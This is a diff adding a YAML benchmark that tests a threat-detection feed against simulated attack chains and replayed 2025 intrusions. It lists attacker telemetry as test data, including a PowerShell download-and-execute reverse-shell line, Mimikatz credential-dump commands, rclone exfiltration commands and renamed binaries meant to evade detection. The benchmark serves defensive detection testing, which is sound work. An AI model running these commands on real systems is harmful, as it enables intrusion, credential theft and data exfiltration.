@@ -1,0 +1,382 @@
+# Delta Attacker-Perspective Coverage & Adversarial Evasion Benchmark
+#
+# Purpose:
+#   Evaluate Delta's compiled feeds/all.csv from a Red Team / Adversary perspective
+#   rather than defense-hygiene self-checks.
+#
+# Two suites:
+#   1. attack_chains: 6 realistic end-to-end post-compromise playbooks, each tested in
+#      BOTH "default" (standard binary names) and "renamed" (every dropped binary renamed
+#      to generic names like svc_upd.exe / /tmp/.kworker to test evasion survivability).
+#   2. dfir_blind_tests: 4 real-world 2025 intrusions documented by The DFIR Report,
+#      faithfully including telemetry Delta CANNOT catch statically (LOLBins, custom RATs,
+#      unlisted storage providers) so misses are exposed honestly.
+
+attack_chains:
+  - id: apac_web_rce_to_intranet
+    name: "APAC Web RCE -> Webshell -> Intranet Pivoting & Persistence"
+    environment: dc
+    description: "Typical China/APAC external web exploitation chain pivoting into internal Windows/Linux servers."
+    steps:
+      - stage: oast
+        label: "Blind RCE/SSRF OOB verification via dnslog/interactsh"
+        events:
+          - type: domain
+            value: "abc123.oast.pro"
+      - stage: webshell
+        label: "AntSword virtual terminal command execution on web server"
+        events:
+          - type: cmdline
+            value: 'sh -c "cd \"/var/www/html\";whoami;echo 9a8b7c;pwd;echo 1d2e3f"'
+      - stage: recon
+        label: "Intranet asset & vuln sweep with fscan"
+        events:
+          - type: process_name
+            value: "/tmp/fscan_amd64"
+            renamed_value: "/tmp/.kworker"
+          - type: cmdline
+            value: "/tmp/fscan_amd64 -h 10.10.0.0/16 -nopoc -noredis"
+            renamed_value: "/tmp/.kworker -h 10.10.0.0/16 -nopoc -noredis"
+      - stage: tunneling
+        label: "Multi-hop SOCKS5 pivot with Stowaway agent"
+        events:
+          - type: process_name
+            value: "/tmp/linux_x64_agent"
+            renamed_value: "/tmp/systemd-logind"
+          - type: cmdline
+            value: "/tmp/linux_x64_agent -c 10.10.1.5:9999 -s p@ss -socks5-proxy 127.0.0.1:1080 -socks5-proxyu op"
+            renamed_value: "/tmp/systemd-logind -c 10.10.1.5:9999 -s p@ss -socks5-proxy 127.0.0.1:1080 -socks5-proxyu op"
+      - stage: privilege_escalation
+        label: "Windows IIS service account PrivEsc via GodPotato"
+        events:
+          - type: process_name
+            value: 'C:\Temp\GodPotato-NET4.exe'
+            renamed_value: 'C:\Temp\upd.exe'
+          - type: cmdline
+            value: 'C:\Temp\GodPotato-NET4.exe -cmd "cmd /c whoami"'
+            renamed_value: 'C:\Temp\upd.exe -cmd "cmd /c whoami"'
+      - stage: lateral_movement
+        label: "MSSQL xp_cmdshell lateral execution via SharpSQLTools"
+        events:
+          - type: process_name
+            value: 'C:\Temp\SharpSQLTools.exe'
+            renamed_value: 'C:\Temp\sqlcheck.exe'
+          - type: cmdline
+            value: 'C:\Temp\SharpSQLTools.exe 10.10.2.20 sa Pass123 master xp_cmdshell whoami'
+            renamed_value: 'C:\Temp\sqlcheck.exe 10.10.2.20 sa Pass123 master xp_cmdshell whoami'
+      - stage: rmm
+        label: "Unattended persistence via RayLink RMM"
+        events:
+          - type: process_name
+            value: 'C:\Program Files\RayLink\RayLink.exe'
+            renamed_value: 'C:\ProgramData\svchost_ui.exe'
+          - type: domain
+            value: "relay.raylink.live"
+
+  - id: ransomware_windows_ad
+    name: "Modern Ransomware Windows AD Domain Takeover & Exfil"
+    environment: dc
+    description: "Human-operated ransomware chain (LockBit/Akira/RansomHub/BlackBasta TTPs)."
+    steps:
+      - stage: rmm
+        label: "Initial persistence via ScreenConnect / Level RMM"
+        events:
+          - type: domain
+            value: "instance-a1b2.screenconnect.com"
+          - type: process_name
+            value: 'C:\Program Files (x86)\ScreenConnect Client\ScreenConnect.ClientService.exe'
+            renamed_value: 'C:\ProgramData\monitor.exe'
+      - stage: recon
+        label: "LAN share sweep with SoftPerfect NetScan & AD dump with AdFind"
+        events:
+          - type: process_name
+            value: 'C:\Users\Public\netscan.exe'
+            renamed_value: 'C:\Users\Public\check.exe'
+          - type: process_name
+            value: 'C:\Users\Public\adfind.exe'
+            renamed_value: 'C:\Users\Public\query.exe'
+          - type: cmdline
+            value: 'C:\Users\Public\adfind.exe -f "(objectcategory=person)"'
+            renamed_value: 'C:\Users\Public\query.exe -f "(objectcategory=person)"'
+      - stage: defense_evasion
+        label: "EDR blinding via EDRSilencer WFP filter + BYOVD driver"
+        events:
+          - type: process_name
+            value: 'C:\Users\Public\EDRSilencer.exe'
+            renamed_value: 'C:\Users\Public\netcfg.exe'
+          - type: cmdline
+            value: 'C:\Users\Public\EDRSilencer.exe blockedr'
+            renamed_value: 'C:\Users\Public\netcfg.exe blockedr'
+          - type: driver_name
+            value: 'C:\Windows\Temp\RTCore64.sys'
+      - stage: credential_access
+        label: "LSASS credential dump via Mimikatz / ProcDump"
+        events:
+          - type: process_name
+            value: 'C:\Temp\procdump64.exe'
+            renamed_value: 'C:\Temp\diag64.exe'
+          - type: cmdline
+            value: 'C:\Temp\m.exe "sekurlsa::logonpasswords" exit'
+            renamed_value: 'C:\Temp\m.exe "sekurlsa::logonpasswords" exit'
+      - stage: lateral_movement
+        label: "Domain lateral movement via PAExec / Impacket wmiexec"
+        events:
+          - type: process_name
+            value: 'C:\Temp\paexec.exe'
+            renamed_value: 'C:\Temp\rem.exe'
+          - type: cmdline
+            value: 'cmd.exe /Q /c whoami 1> \\127.0.0.1\ADMIN$\__1700000.1 2>&1'
+      - stage: exfiltration
+        label: "Bulk exfiltration via Rclone to Backblaze B2 / MEGA"
+        events:
+          - type: process_name
+            value: 'C:\Users\Public\rclone.exe'
+            renamed_value: 'C:\Users\Public\svchost_sync.exe'
+          - type: cmdline
+            value: 'C:\Users\Public\rclone.exe copy \\filesrv\finance b2:stolen-bucket --transfers 16 --no-check-certificate'
+            renamed_value: 'C:\Users\Public\svchost_sync.exe copy \\filesrv\finance b2:stolen-bucket --transfers 16 --no-check-certificate'
+          - type: domain
+            value: "s3.us-west-004.backblazeb2.com"
+
+  - id: linux_cloud_k8s_intrusion
+    name: "Linux Production Server & Kubernetes Container Escape Chain"
+    environment: dc
+    description: "Compromised Linux/K8s workload escalating to cluster admin and exfiltrating cloud data."
+    steps:
+      - stage: recon
+        label: "Local PrivEsc enumeration via linpeas & process snooping via pspy"
+        events:
+          - type: process_name
+            value: "/tmp/pspy64"
+            renamed_value: "/tmp/.dbus-check"
+          - type: cmdline
+            value: "/bin/sh /tmp/linpeas.sh -a"
+            renamed_value: "/bin/sh /tmp/check.sh -a"
+      - stage: cloud_k8s
+        label: "Kubernetes container escape & cluster recon with CDK"
+        events:
+          - type: process_name
+            value: "/tmp/cdk_linux_amd64"
+            renamed_value: "/tmp/k8s-probe"
+          - type: cmdline
+            value: "/tmp/cdk_linux_amd64 evaluate --full"
+            renamed_value: "/tmp/k8s-probe evaluate --full"
+      - stage: tunneling
+        label: "Persistent mesh VPN / reverse tunnel via EasyTier & Cloudflared"
+        events:
+          - type: process_name
+            value: "/tmp/easytier-core"
+            renamed_value: "/tmp/net-sync"
+          - type: domain
+            value: "public.easytier.cn"
+          - type: domain
+            value: "random-tunnel.trycloudflare.com"
+      - stage: exfiltration
+        label: "Direct cloud storage exfiltration via s5cmd / ossutil / transfer.zip"
+        events:
+          - type: process_name
+            value: "/tmp/s5cmd"
+            renamed_value: "/tmp/sync-bin"
+          - type: process_name
+            value: "/tmp/ossutil64"
+            renamed_value: "/tmp/backup-bin"
+          - type: domain
+            value: "transfer.zip"
+
+  - id: entra_identity_aitm
+    name: "Entra ID / SaaS AiTM Phishing & Cloud Identity Takeover"
+    environment: office
+    description: "Adversary-in-the-Middle token theft followed by Entra ID & mailbox enumeration."
+    steps:
+      - stage: exploitation
+        label: "AiTM session hijacking proxy (Evilginx) on operator infra"
+        events:
+          - type: process_name
+            value: "/opt/evilginx/evilginx"
+            renamed_value: "/opt/proxy/nginx-edge"
+      - stage: cloud_k8s
+        label: "Entra ID tenant dump via ROADtools & AADInternals"
+        events:
+          - type: process_name
+            value: "/usr/local/bin/roadrecon"
+            renamed_value: "/tmp/sync-id"
+          - type: cmdline
+            value: "powershell -c Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph"
+      - stage: exfiltration
+        label: "Stolen tokens/exports pushed to Discord webhook / Dropbox API"
+        events:
+          - type: url
+            value: "https://discord.com/api/webhooks/1234567890/AbCdEfGhIjKlMnOp"
+          - type: domain
+            value: "content.dropboxapi.com"
+
+  - id: supply_chain_dev_compromise
+    name: "Supply-Chain Package Poisoning on Developer / CI Workstation"
+    environment: office
+    description: "Malicious npm/PyPI postinstall fetching stage-2 payload, exfiltrating secrets, and persisting."
+    steps:
+      - stage: temp_staging
+        label: "Stage-2 loader fetched from Pastebin / Rentry / Gofile"
+        events:
+          - type: url
+            value: "https://pastebin.com/raw/AbCd1234"
+          - type: domain
+            value: "store1.gofile.io"
+      - stage: exfiltration
+        label: "Env vars & SSH keys exfiltrated via Telegram Bot API / Webhook.site"
+        events:
+          - type: url
+            value: "https://api.telegram.org/bot123456:ABC-DEF1234/sendDocument"
+          - type: domain
+            value: "webhook.site"
+      - stage: tunneling
+        label: "Living-off-trusted developer persistence via VS Code Tunnel"
+        events:
+          - type: process_name
+            value: 'C:\Users\dev\AppData\Local\code-tunnel.exe'
+            renamed_value: 'C:\Users\dev\AppData\Local\helper.exe'
+          - type: domain
+            value: "usw2.rel.tunnels.api.visualstudio.com"
+
+  - id: offensive_ai_agent_pentest
+    name: "Autonomous Offensive AI Agent Automated Recon & Exploit"
+    environment: dc
+    description: "Automated LLM-driven offensive agent scanning web edge, validating blind bugs, and invoking scanners."
+    steps:
+      - stage: recon
+        label: "Autonomous AI pentest agent HTTP probing (ARTEX / CAI / PentAGI)"
+        events:
+          - type: useragent
+            value: "PentAGI-Agent/1.2"
+          - type: useragent
+            value: "Nuclei - Open-source project (github.com/projectdiscovery/nuclei)"
+      - stage: oast
+        label: "Automated blind SSRF/RCE callback check via Interactsh / Burp"
+        events:
+          - type: domain
+            value: "xyz987.oastify.com"
+      - stage: exploitation
+        label: "Automated SQLi / template exploitation via sqlmap"
+        events:
+          - type: useragent
+            value: "sqlmap/1.8.12#stable (https://sqlmap.org)"
+          - type: process_name
+            value: "/usr/bin/naabu"
+            renamed_value: "/tmp/pcheck"
+
+dfir_blind_tests:
+  - id: dfir_2025_09_blurring_the_lines
+    name: "The DFIR Report (2025-09): Blurring the Lines (3 Ransomware Gangs)"
+    source: "https://thedfirreport.com/2025/09/"
+    description: "SectopRAT -> Betruger -> SystemBC -> RDP + Impacket wmiexec -> WinRAR + WinSCP FTP exfil"
+    steps:
+      - stage: initial_access
+        label: "SectopRAT / Betruger custom malware loader (expected static gap)"
+        expected_static_boundary: true
+        events:
+          - type: process_name
+            value: 'C:\Users\victim\Downloads\EarthTimeSetup.exe'
+      - stage: tunneling
+        label: "SystemBC SOCKS5 proxy malware (custom binary, expected static gap)"
+        expected_static_boundary: true
+        events:
+          - type: process_name
+            value: 'C:\ProgramData\sysbc.exe'
+      - stage: lateral_movement
+        label: "Impacket wmiexec remote command execution on file/backup servers"
+        events:
+          - type: cmdline
+            value: 'cmd.exe /Q /c dir \\10.0.0.5\c$ 1> \\127.0.0.1\ADMIN$\__1726000.1 2>&1'
+      - stage: exfiltration
+        label: "WinRAR staging + WinSCP exfiltration to cloud FTP"
+        events:
+          - type: process_name
+            value: 'C:\Users\Public\WinSCP.exe'
+            renamed_value: 'C:\Users\Public\ftpclient.exe'
+
+  - id: dfir_2025_06_hide_your_rdp_ransomhub
+    name: "The DFIR Report (2025-06): Hide Your RDP -> RansomHub"
+    source: "https://thedfirreport.com/2025/06/"
+    description: "RDP password spray -> Mimikatz + NirSoft -> SMB spread -> Rclone SFTP exfil"
+    steps:
+      - stage: initial_access
+        label: "External RDP password spray (auth behavioral rule, expected static gap)"
+        expected_static_boundary: true
+        events:
+          - type: process_name
+            value: 'C:\Windows\System32\svchost.exe'
+      - stage: credential_access
+        label: "Mimikatz + NirSoft WebBrowserPassView credential harvesting"
+        events:
+          - type: process_name
+            value: 'C:\Temp\mimikatz.exe'
+            renamed_value: 'C:\Temp\audit.exe'
+          - type: cmdline
+            value: 'C:\Temp\audit.exe "sekurlsa::logonpasswords" "lsadump::sam" exit'
+          - type: process_name
+            value: 'C:\Temp\WebBrowserPassView.exe'
+            renamed_value: 'C:\Temp\bview.exe'
+      - stage: exfiltration
+        label: "Rclone exfiltration of compressed archives over SFTP"
+        events:
+          - type: process_name
+            value: 'C:\ProgramData\rclone.exe'
+            renamed_value: 'C:\ProgramData\sync64.exe'
+          - type: cmdline
+            value: 'C:\ProgramData\rclone.exe copy D:\Shares remote:exfil --ignore-existing --auto-confirm --multi-thread-streams 12'
+            renamed_value: 'C:\ProgramData\sync64.exe copy D:\Shares remote:exfil --ignore-existing --auto-confirm --multi-thread-streams 12'
+
+  - id: dfir_2025_04_navigating_the_fog
+    name: "The DFIR Report (2025-04): Navigating Through The Fog"
+    source: "https://thedfirreport.com/2025/04/"
+    description: "SonicWall VPN -> AnyDesk (PS scripted) + Sliver C2 + Proxychains + Powercat"
+    steps:
+      - stage: rmm
+        label: "Scripted AnyDesk deployment for persistent remote access"
+        events:
+          - type: process_name
+            value: 'C:\ProgramData\AnyDesk.exe'
+            renamed_value: 'C:\ProgramData\support.exe'
+          - type: domain
+            value: "relay-1a2b3c.net.anydesk.com"
+      - stage: c2
+        label: "Sliver C2 implant/server execution"
+        events:
+          - type: process_name
+            value: "/opt/tools/sliver-server"
+            renamed_value: "/opt/tools/appd"
+      - stage: tunneling
+        label: "Linux Proxychains pivoting through compromised host"
+        events:
+          - type: process_name
+            value: "/usr/bin/proxychains4"
+            renamed_value: "/tmp/pwrap"
+      - stage: lateral_movement
+        label: "Powercat PowerShell reverse shell/relay (potential gap if uncataloged)"
+        events:
+          - type: cmdline
+            value: "powershell -ep bypass -c IEX (New-Object Net.WebClient).DownloadString('http://10.1.1.5/powercat.ps1'); powercat -c 10.1.1.5 -p 4444 -e cmd"
+
+  - id: dfir_2025_12_lynx_ransomware
+    name: "The DFIR Report (2025-12): Cat's Got Your Files (Lynx Ransomware)"
+    source: "https://thedfirreport.com/2025/12/"
+    description: "Compromised RDP -> DA lookalike -> 7-Zip + temp.sh exfil -> Backup kill + Lynx"
+    steps:
+      - stage: lateral_movement
+        label: "Stolen DA RDP logon & lookalike admin account (behavioral, expected static gap)"
+        expected_static_boundary: true
+        events:
+          - type: cmdline
+            value: "net user adm1n P@ssw0rd123 /add /domain"
+      - stage: exfiltration
+        label: "7-Zip archives uploaded to temp.sh anonymous drop"
+        events:
+          - type: domain
+            value: "temp.sh"
+          - type: url
+            value: "https://temp.sh/upload"
+      - stage: exfiltration
+        label: "Alternate ransomware S3 exfil to Wasabi cloud storage (potential gap check)"
+        events:
+          - type: domain
+            value: "s3.us-east-1.wasabisys.com"
